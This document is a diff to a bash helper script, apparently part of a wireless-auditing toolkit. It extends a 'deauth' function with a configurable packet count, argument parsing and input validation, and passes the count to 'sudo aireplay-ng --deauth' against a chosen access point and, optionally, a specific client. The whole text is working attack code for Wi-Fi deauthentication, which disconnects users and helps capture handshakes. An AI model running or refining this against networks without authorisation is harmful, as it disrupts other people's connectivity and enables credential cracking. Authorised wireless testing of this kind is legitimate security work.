@@ -372,13 +372,23 @@ scan() {
 
 deauth() {
   if [[ "$1" != "-d" || -z "$2" ]]; then
-    echo "usage: deauth -d <BSSID> [-c <CLIENT>]"
+    echo "usage: deauth -d <BSSID> [-c <CLIENT>] [-n <COUNT>]"
     return 1
   fi
   local bssid="$2"
   local client=""
-  if [[ "$3" == "-c" && -n "$4" ]]; then
-    client="$4"
+  local count=20
+  shift 2
+  while [[ $# -gt 0 ]]; do
+    case "$1" in
+      -c) client="$2"; shift 2 ;;
+      -n) count="$2"; shift 2 ;;
+      *) shift ;;
+    esac
+  done
+  if ! [[ "$count" =~ ^[0-9]+$ ]] || [[ "$count" -lt 1 ]]; then
+    echo "Invalid -n count: $count"
+    return 1
   fi
   # If a capture is already locked on this same target, deauth
   # alongside it instead of knocking it down.
@@ -413,11 +423,11 @@ deauth() {
     fi
   fi
   if [[ -n "$client" ]]; then
-    echo "Deauth: $client from $bssid (20 packets)"
-    sudo aireplay-ng --ignore-negative-one --deauth 20 -a "$bssid" -c "$client" mon0
+    echo "Deauth: $client from $bssid ($count packets)"
+    sudo aireplay-ng --ignore-negative-one --deauth "$count" -a "$bssid" -c "$client" mon0
   else
-    echo "Deauth: all clients of $bssid (20 packets)"
-    sudo aireplay-ng --ignore-negative-one --deauth 20 -a "$bssid" mon0
+    echo "Deauth: all clients of $bssid ($count packets)"
+    sudo aireplay-ng --ignore-negative-one --deauth "$count" -a "$bssid" mon0
   fi
 }
 EOF
